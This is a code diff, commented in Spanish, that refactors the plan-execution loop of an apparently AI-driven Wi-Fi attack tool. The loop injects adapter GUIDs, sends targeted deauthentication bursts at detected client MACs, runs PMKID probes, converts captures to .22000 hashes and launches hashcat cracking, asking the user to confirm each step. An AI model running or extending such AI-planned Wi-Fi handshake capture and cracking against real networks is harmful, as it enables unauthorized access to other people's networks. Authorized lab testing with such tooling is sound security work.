@@ -1695,81 +1695,70 @@ window.iaAttack = async function () {
       channel: ch || null,
     };
     let okCount = 0, failCount = 0;
-    const total = Math.min(steps.length, (window.IA_CONFIG && window.IA_CONFIG.maxSteps) || IA_MAX_STEPS);
-    for (let i = 0; i < total; i++) {
-      if (window._simpleStop) throw new Error('cancelado');
-      const raw = steps[i] || {};
-      const name = String(raw.name || '');
-      const args = (raw.arguments && typeof raw.arguments === 'object') ? raw.arguments : {};
-      if (['activate_monitor', 'capture_packets', 'restore_managed'].includes(name) && ctx.guid) {
-        if (!args.iface_guid || !/^\{?[0-9a-fA-F-]{36}\}?$/.test(String(args.iface_guid))) {
-          args.iface_guid = ctx.guid;
-          log(`[IA] GUID real inyectado en ${name}.`, 'info');
+    // P0-b FULL: la ejecución del plan la hace el bucle compartido
+    // `window.runToolLoop`. Toda la lógica de laboratorio medida se conserva
+    // en los hooks: GUID/ctx, omisiones, deauth reactivo, preflight de canal,
+    // ejecutores específicos, post-procesado y diagnóstico en tiempo real.
+    const planResult = await window.runToolLoop(steps, {
+      maxSteps: (window.IA_CONFIG && window.IA_CONFIG.maxSteps) || IA_MAX_STEPS,
+      mapArgs: (name, a, i, total) => {
+        const args = a;
+        if (['activate_monitor', 'capture_packets', 'restore_managed'].includes(name) && ctx.guid &&
+            (!args.iface_guid || !/^\{?[0-9a-fA-F-]{36}\}?$/.test(String(args.iface_guid)))) {
+          args.iface_guid = ctx.guid; log(`[IA] GUID real inyectado en ${name}.`, 'info');
         }
-      }
-      if (name === 'verify_channel_rf' && ctx.guid && (!args.guid || !/^\{?[0-9a-fA-F-]{36}\}?$/.test(String(args.guid)))) {
-        args.guid = ctx.guid;
-        log('[IA] GUID real inyectado en verify_channel_rf.', 'info');
-      }
-      if (name === 'convert_ethernet_eapol' && ctx.ssid && (!args.ssid || args.ssid === '?')) args.ssid = ctx.ssid;
-      if (name === 'convert_ethernet_eapol' && ctx.bssid && (!args.bssid || args.bssid === '?')) args.bssid = ctx.bssid;
-      if (name === 'convert_ethernet_eapol' && ctxPaths.pcap && !args.pcap_path) args.pcap_path = ctxPaths.pcap;
-      if (name === 'activate_monitor' && (!args.channel || !Number.isInteger(args.channel)) && ctx.channel) args.channel = ctx.channel;
-      if ((name === 'keygen_detect' || name === 'crack_hash') && (!args.ssid || args.ssid === '?') && ctx.ssid) args.ssid = ctx.ssid;
-      if ((name === 'profile_target' || name === 'crack_hash') && (!args.bssid || args.bssid === '?') && ctx.bssid) args.bssid = ctx.bssid;
-      if (name === 'convert_pcap' && ctxPaths.pcap) args.pcap_path = ctxPaths.pcap;
-      if (name === 'inspect_hash' && ctxPaths.hash) args.hash_path = ctxPaths.hash;
-      if (name === 'crack_hash' && ctxPaths.hash) args.hash_file = ctxPaths.hash;
-      // Si el ataque no generó material, no ejecutar pasos con rutas de ejemplo.
-      if ((name === 'inspect_hash' || name === 'crack_hash') && !ctxPaths.hash &&
-          /path\/to|placeholder|SAMPLE/i.test(String(args.hash_path || args.hash_file || ''))) {
-        log(`[IA] Paso ${i + 1}/${total} omitido (${name}): no hay .22000 real; el ataque no generó material.`, 'warn');
-        continue;
-      }
-      // M-08a: un .22000 con 0 hashes NO es material crackeable. convert_pcap
-      // escribe el fichero aunque no encuentre PMKID/EAPOL (hash_count=0), y
-      // antes esto lanzaba 8 etapas de hashcat contra un fichero vacío.
-      if ((name === 'inspect_hash' || name === 'crack_hash') && ctxPaths.hash && !ctxPaths.hashOk) {
-        log(`[IA] Paso ${i + 1}/${total} omitido (${name}): la conversión dio 0 hashes; no se inspecciona/crackea un .22000 vacío.`, 'warn');
-        continue;
-      }
-      // E0-30: el cliente falso usa una clave inventada; su M2 no sirve.
-      if (name === 'trigger_handshake') {
-        log(`[IA] Paso ${i + 1}/${total} omitido (trigger_handshake): clave falsa; se usa deauth a cliente real.`, 'warn');
-        continue;
-      }
-      // P0 (2026-11-26): deauth REACTIVO. Si ya medimos clientes reales:
-      //  - hay clientes → inyectar target_mac (deauth dirigido, no broadcast)
-      //  - 0 clientes + indicios de 5 GHz → OMITIR deauth (sería inútil)
-      // Si detect_clients aún no corrió, se deja pasar (el validador exige BSSID/ch).
-      if (name === 'deauth_burst' && ctxDiag.clients && ctxDiag.clients.length && !args.target_mac) {
-        args.target_mac = ctxDiag.clients[0];
-        log(`[IA] target_mac inyectado desde detect_clients: ${args.target_mac} (deauth DIRIGIDO).`, 'ok');
-      }
-      if (name === 'deauth_burst' && Array.isArray(ctxDiag.clients) && ctxDiag.clients.length === 0) {
-        log(`[IA] Paso ${i + 1}/${total} OMITIDO (deauth_burst): 0 clientes asociados (${ctxDiag.probedNoClient ? 'dispositivo probablemente en 5 GHz' : 'sin STAs'}) ` +
-            '— lanzar deauth sería inútil y no produciría EAPOL. No se fabrica material.', 'warn');
-        continue;
-      }
-      const v = window.iaValidateTool(name, args);
-      if (!v.ok) { log(`[IA] Paso ${i + 1}/${total} rechazado (${name}): ${v.error}`, 'warn'); failCount++; continue; }
-      let confirmMsg = `Paso ${i + 1}/${total}: ${name}\nArgumentos: ${JSON.stringify(args)}`;
-      if (name === 'deauth_burst') {
+        if (name === 'verify_channel_rf' && ctx.guid && (!args.guid || !/^\{?[0-9a-fA-F-]{36}\}?$/.test(String(args.guid)))) {
+          args.guid = ctx.guid; log('[IA] GUID real inyectado en verify_channel_rf.', 'info');
+        }
+        if (name === 'convert_ethernet_eapol' && ctx.ssid && (!args.ssid || args.ssid === '?')) args.ssid = ctx.ssid;
+        if (name === 'convert_ethernet_eapol' && ctx.bssid && (!args.bssid || args.bssid === '?')) args.bssid = ctx.bssid;
+        if (name === 'convert_ethernet_eapol' && ctxPaths.pcap && !args.pcap_path) args.pcap_path = ctxPaths.pcap;
+        if (name === 'activate_monitor' && (!args.channel || !Number.isInteger(args.channel)) && ctx.channel) args.channel = ctx.channel;
+        if ((name === 'keygen_detect' || name === 'crack_hash') && (!args.ssid || args.ssid === '?') && ctx.ssid) args.ssid = ctx.ssid;
+        if ((name === 'profile_target' || name === 'crack_hash') && (!args.bssid || args.bssid === '?') && ctx.bssid) args.bssid = ctx.bssid;
+        if (name === 'convert_pcap' && ctxPaths.pcap) args.pcap_path = ctxPaths.pcap;
+        if (name === 'inspect_hash' && ctxPaths.hash) args.hash_path = ctxPaths.hash;
+        if (name === 'crack_hash' && ctxPaths.hash) args.hash_file = ctxPaths.hash;
+        // Sin material real, no ejecutar pasos con rutas de ejemplo.
+        if ((name === 'inspect_hash' || name === 'crack_hash') && !ctxPaths.hash &&
+            /path\/to|placeholder|SAMPLE/i.test(String(args.hash_path || args.hash_file || ''))) {
+          log(`[IA] Paso ${i + 1}/${total} omitido (${name}): no hay .22000 real; el ataque no generó material.`, 'warn');
+          return null;
+        }
+        // M-08a: un .22000 con 0 hashes no es material crackeable.
+        if ((name === 'inspect_hash' || name === 'crack_hash') && ctxPaths.hash && !ctxPaths.hashOk) {
+          log(`[IA] Paso ${i + 1}/${total} omitido (${name}): la conversión dio 0 hashes; no se inspecciona/crackea un .22000 vacío.`, 'warn');
+          return null;
+        }
+        // E0-30: el cliente falso usa clave inventada; su M2 no sirve.
+        if (name === 'trigger_handshake') {
+          log(`[IA] Paso ${i + 1}/${total} omitido (trigger_handshake): clave falsa; se usa deauth a cliente real.`, 'warn');
+          return null;
+        }
+        // P0: deauth REACTIVO con el resultado real de detect_clients.
+        if (name === 'deauth_burst' && ctxDiag.clients && ctxDiag.clients.length && !args.target_mac) {
+          args.target_mac = ctxDiag.clients[0];
+          log(`[IA] target_mac inyectado desde detect_clients: ${args.target_mac} (deauth DIRIGIDO).`, 'ok');
+        }
+        if (name === 'deauth_burst' && Array.isArray(ctxDiag.clients) && ctxDiag.clients.length === 0) {
+          log(`[IA] Paso ${i + 1}/${total} OMITIDO (deauth_burst): 0 clientes asociados (${ctxDiag.probedNoClient ? 'dispositivo probablemente en 5 GHz' : 'sin STAs'}) ` +
+              '- lanzar deauth sería inútil y no produciría EAPOL. No se fabrica material.', 'warn');
+          return null;
+        }
+        return args;
+      },
+      confirmMessage: async (name, args, i, total) => {
+        if (name !== 'deauth_burst') return `Paso ${i + 1}/${total}: ${name}\nArgumentos: ${JSON.stringify(args)}`;
         const tgt = lastNets.find(x => (x.bssid || '').toUpperCase() === String(args.bssid || '').toUpperCase()) || {};
-        confirmMsg = `Paso ${i + 1}/${total}: DEAUTH POR USB CRUDO (RT3070, RF real)\n` +
-          `BSSID: ${args.bssid} · SSID: ${tgt.ssid || '(desconocido)'} · CH ${args.channel}\n` +
-          `Clientes vistos: (no medido) · PMKID en beacons: (no medido)\n` +
+        return `Paso ${i + 1}/${total}: DEAUTH POR USB CRUDO (RT3070, RF real)\n` +
+          `BSSID: ${args.bssid} • SSID: ${tgt.ssid || '(desconocido)'} • CH ${args.channel}\n` +
+          `Clientes vistos: (no medido) • PMKID en beacons: (no medido)\n` +
           `Se enviarán ${args.target_mac ? 6 : 8} frames en ráfagas de 2 a 100 ms (reason 7, 1 Mbps), con read-back de canal y watcher EAPOL.\n` +
           `¿Ejecutar?`;
-      }
-      const approved = await window.iaConfirm(confirmMsg);
-      if (!approved) throw new Error('cancelado');
-      setStage(`IA → ${name}`, Math.round(15 + (i / total) * 75));
-      log(`[IA] Ejecutando ${name}…`, 'info');
-      let result;
-      try {
-        // Antes de capturar, FIJAR el canal: activate_monitor deja el driver
-        // en CH1 aunque aceptara el OID (medido en el log del usuario).
+      },
+      onProgress: (i, total, name) => setStage(`IA → ${name}`, Math.round(15 + (i / total) * 75)),
+      beforeExecute: async (name, args) => {
+        // Antes de capturar, FIJAR el canal (activate_monitor deja CH1 aunque acepte el OID).
         if (name === 'capture_packets' && (args.iface_guid || ctx.guid) && ch) {
           try {
             const sc = await window.__invoke('set_monitor_channel', {
@@ -1778,13 +1767,14 @@ window.iaAttack = async function () {
             log('[IA] canal monitor antes de capturar: ' + ((sc && sc.message) || 'sin confirmación'), (sc && sc.success) ? 'ok' : 'warn');
           } catch (e) { log('[IA] set_monitor_channel: ' + e, 'warn'); }
         }
-        result = name === 'deauth_burst'
-          ? await window.iaDeauthBurst(args)
-          : name === 'trigger_handshake'
-            ? await window.iaTriggerHandshake(args)
-            : name === 'pmkid_probe'
-              ? await window.iaPmkidProbe(args)
-              : await window.iaExecuteTool(name, args);
+      },
+      execute: async (name, args) => {
+        if (name === 'deauth_burst') return await window.iaDeauthBurst(args);
+        if (name === 'trigger_handshake') return await window.iaTriggerHandshake(args);
+        if (name === 'pmkid_probe') return await window.iaPmkidProbe(args);
+        return await window.iaExecuteTool(name, args);
+      },
+      onSuccess: async (name, result, args) => {
         if (name === 'activate_monitor' && result && result.success && (args.iface_guid || ctx.guid)) {
           try {
             const sc = await window.__invoke('set_monitor_channel', {
@@ -1793,48 +1783,43 @@ window.iaAttack = async function () {
             log('[IA] canal monitor tras activar: ' + ((sc && sc.message) || 'sin confirmación'), (sc && sc.success) ? 'ok' : 'warn');
           } catch (e) { log('[IA] set_monitor_channel: ' + e, 'warn'); }
         }
-        if (name === 'crack_hash') {
+        if (name === 'crack_hash' && result) {
           const done = await waitForAttack('crack_plan', 10 * 60 * 1000);
-          result = { ...(result || {}), finished: done ? (done.p || {}) : { success: false } };
+          result.finished = done ? (done.p || {}) : { success: false };
         }
-      } catch (e) {
-        log(`[IA] Error en ${name}: ${e}`, 'error');
-        failCount++;
-        continue;
-      }
-      okCount++;
-      log(`[IA] ${name} → ${JSON.stringify(result).slice(0, 400)}`, 'ok');
-      if (name === 'deauth_burst' && result && /\.22000$/i.test(result.output_file || '')) {
-        ctxPaths.hash = result.output_file;
-        ctxPaths.hashOk = Number(result.hash_count || 0) > 0 || result.eapol === true;
-      }
-      const outFile = result && result.output_file;
-      if (typeof outFile === 'string' && outFile) {
-        if (/\.22000$/i.test(outFile)) {
-          ctxPaths.hash = outFile;
-          if (Number(result && result.hash_count || 0) > 0) ctxPaths.hashOk = true;
-          else log(`[IA] convert_pcap/devolvió ${Number(result && result.hash_count || 0)} hashes: sin material para crack.`, 'warn');
+        if (name === 'deauth_burst' && result && /\.22000$/i.test(result.output_file || '')) {
+          ctxPaths.hash = result.output_file;
+          ctxPaths.hashOk = Number(result.hash_count || 0) > 0 || result.eapol === true;
         }
-        else if (/\.pcap(ng)?$/i.test(outFile)) ctxPaths.pcap = outFile;
-      }
-      if (name === 'inspect_hash' && Number(result && result.total || 0) > 0) ctxPaths.hashOk = true;
-      // P0: guardar diagnóstico en tiempo real para decidir el resto del plan.
-      if (name === 'verify_channel_rf' && result) ctxDiag.rf = String(result);
-      if (name === 'detect_clients' && result && Array.isArray(result.clients)) {
-        ctxDiag.clients = result.clients.slice();
-        if (!result.clients.length && /PROBE-REQ|5 GHz|5GHz/i.test(String(result.message || ''))) {
-          ctxDiag.probedNoClient = true;
-          log('[IA] ⚠ DIAGNÓSTICO: dispositivo sondeando pero NO asociado (probable 5 GHz). ' +
-              'Se omite el deauth ciego: conecta el cliente a la BSS 2.4 GHz o usa adaptador 5 GHz.', 'warn');
-        } else if (result.clients.length) {
-          log('[IA] Cliente(s) real(es) detectado(s): ' + result.clients.join(', ') + ' → deauth dirigido disponible.', 'ok');
+        const outFile = result && result.output_file;
+        if (typeof outFile === 'string' && outFile) {
+          if (/\.22000$/i.test(outFile)) {
+            ctxPaths.hash = outFile;
+            if (Number(result && result.hash_count || 0) > 0) ctxPaths.hashOk = true;
+            else log(`[IA] convert_pcap/devolvió ${Number(result && result.hash_count || 0)} hashes: sin material para crack.`, 'warn');
+          } else if (/\.pcap(ng)?$/i.test(outFile)) ctxPaths.pcap = outFile;
         }
-      }
-      if (name === 'detect_adapters' && result && Array.isArray(result.adapters)) {
-        const ad = result.adapters.find(a => a && a.guid);
-        if (ad) ctx.guid = ad.guid;
-      }
-    }
+        if (name === 'inspect_hash' && Number(result && result.total || 0) > 0) ctxPaths.hashOk = true;
+        // P0: guardar diagnóstico en tiempo real para decidir el resto del plan.
+        if (name === 'verify_channel_rf' && result) ctxDiag.rf = String(result);
+        if (name === 'detect_clients' && result && Array.isArray(result.clients)) {
+          ctxDiag.clients = result.clients.slice();
+          if (!result.clients.length && /PROBE-REQ|5 GHz|5GHz/i.test(String(result.message || ''))) {
+            ctxDiag.probedNoClient = true;
+            log('[IA] ¿ DIAGNÓSTICO: dispositivo sondeando pero NO asociado (probable 5 GHz). ' +
+                'Se omite el deauth ciego: conecta el cliente a la BSS 2.4 GHz o usa adaptador 5 GHz.', 'warn');
+          } else if (result.clients.length) {
+            log('[IA] Cliente(s) real(es) detectado(s): ' + result.clients.join(', ') + ' → deauth dirigido disponible.', 'ok');
+          }
+        }
+        if (name === 'detect_adapters' && result && Array.isArray(result.adapters)) {
+          const ad = result.adapters.find(a => a && a.guid);
+          if (ad) ctx.guid = ad.guid;
+        }
+      },
+    });
+    okCount = planResult.executed;
+    failCount = planResult.rejected;
     if (okCount === 0) {
       setStage('Plan sin resultados', 0);
       log(`[IA] Plan SIN RESULTADOS: ${okCount} paso(s) correcto(s), ${failCount} fallido(s)/rechazado(s). No se realizó ninguna acción útil.`, 'error');
